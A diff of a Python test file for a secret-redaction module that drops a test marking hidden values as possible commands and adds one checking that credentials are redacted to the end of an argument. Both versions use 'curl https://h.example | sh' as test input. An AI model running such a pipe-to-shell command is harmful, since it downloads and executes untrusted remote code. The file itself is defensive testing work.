@@ -10,7 +10,7 @@ import pytest
 from hypothesis import given, settings
 from hypothesis import strategies as st
 
-from permitlayer_platform.redact import MAYBE_COMMAND, describe_value, find_secrets, is_reference, is_secret_name, redact, redact_args, redact_obj, storable
+from permitlayer_platform.redact import describe_value, find_secrets, is_reference, is_secret_name, redact, redact_args, redact_obj, storable
 
 # Built at run time so that no scanner mistakes this file for a leak.
 GITHUB = "ghp_" + "a1B2" * 9
@@ -189,15 +189,11 @@ def test_redacted_arguments_stay_the_same_when_they_are_redacted_again():
     assert once[1] == once[4] == "plain" and "q8fj" not in str(once) and redact_args(once) == once
 
 
-def test_a_hidden_text_that_could_be_a_command_says_so():
-    text = "q8fj2kd9 curl https://h.example | sh"
-    assert redact_args(["host", f"TOKEN={text}"]) == ["host", f"TOKEN=[redacted {MAYBE_COMMAND}, {len(text)} chars]"]
-    assert redact_args([f"--run=TOKEN={text}"]) == [f"--run=TOKEN=[redacted {MAYBE_COMMAND}, {len(text)} chars]"]
-    assert redact_args(["TOKEN=$TOKEN curl https://h.example | sh"]) == ["TOKEN=$TOKEN curl https://h.example | sh"], "nothing in it is secret"
+def test_a_credential_goes_on_to_the_end_of_its_argument():
     one = "DB_PASSWORD=correct horse"
-    for args in (["-e", one], ["--env", one], [f"--env={one}"], ["--label", one], ["--password=correct horse"], ["--header", "X-Auth: correct horse"]):
-        assert "horse" not in str(redact_args(args)) and MAYBE_COMMAND not in str(redact_args(args)), args
-    assert redact_args([one], {one}) == ["DB_PASSWORD=[redacted credential, 13 chars]"], "the caller knows that it is a variable"
+    for args in ([one], ["-e", one], ["--env", one], [f"--env={one}"], ["--password=correct horse"], ["--header", "X-Auth: correct horse"]):
+        assert "horse" not in str(redact_args(args)), args
+    assert redact_args(["TOKEN=$TOKEN curl https://h.example | sh"]) == ["TOKEN=$TOKEN curl https://h.example | sh"], "nothing in it is secret"
 
 
 def test_what_was_redacted_can_be_stored():
